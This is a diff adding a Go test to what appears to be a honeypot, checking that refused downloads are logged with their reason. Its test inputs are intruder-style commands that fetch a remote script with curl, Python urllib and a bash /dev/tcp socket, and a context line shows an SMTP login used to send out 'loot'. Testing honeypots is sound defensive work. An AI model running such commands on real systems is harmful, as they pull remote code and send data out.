@@ -12,6 +12,7 @@ import (
 	"github.com/the-it-dept/honeypot/internal/loot"
 	"github.com/the-it-dept/honeypot/internal/names"
 	"github.com/the-it-dept/honeypot/internal/shell"
+	"github.com/the-it-dept/honeypot/internal/svc"
 	"github.com/the-it-dept/honeypot/internal/world"
 )
 
@@ -243,5 +244,29 @@ s=smtplib.SMTP("smtp.gmail.com",587); s.starttls(); s.login("a@example.com","any
 	l := b.events(event.LootSent)
 	if len(l) != 1 || l[0].Data["account"] != "a@example.com" || len(event.Strings(l[0].Data["baits"])) == 0 {
 		t.Errorf("in the log: %v", l)
+	}
+}
+
+// Why nothing was fetched is in the log, whatever the visitor saw instead.
+func TestTheRuleIsInTheLog(t *testing.T) {
+	quicker(t)
+	const rule = "not fetched: the hour's budget is spent"
+	for line, want := range map[string]string{
+		"curl -sm 2 http://192.0.2.60/a.sh": rule,
+		"python3 -c 'import urllib.request as u; u.urlopen(\"http://192.0.2.60/a.sh\", timeout=2)' 2>/dev/null":                          rule,
+		"exec 3<>/dev/tcp/pastebin.com/80; printf 'GET /a.sh HTTP/1.1\\r\\nHost: pastebin.com\\r\\n\\r\\n' >&3; timeout 1 head -n 1 <&3": rule,
+		"curl -sm 2 -d a=b 'http://192.0.2.60/a.sh?b=c'":                                                                                 moreThanAsked,
+	} {
+		b := newSeat(t)
+		b.d.Fetch = &fetcher{err: fmt.Errorf("%w: the hour's budget is spent", svc.ErrFetchRefused)}
+		b.run(line)
+		l := b.events(event.Download)
+		if len(l) == 0 {
+			t.Errorf("%s: nothing in the log", line)
+			continue
+		}
+		if s, _ := l[len(l)-1].Data["outcome"].(string); !strings.HasSuffix(s, want) {
+			t.Errorf("%s: %q", line, s)
+		}
 	}
 }
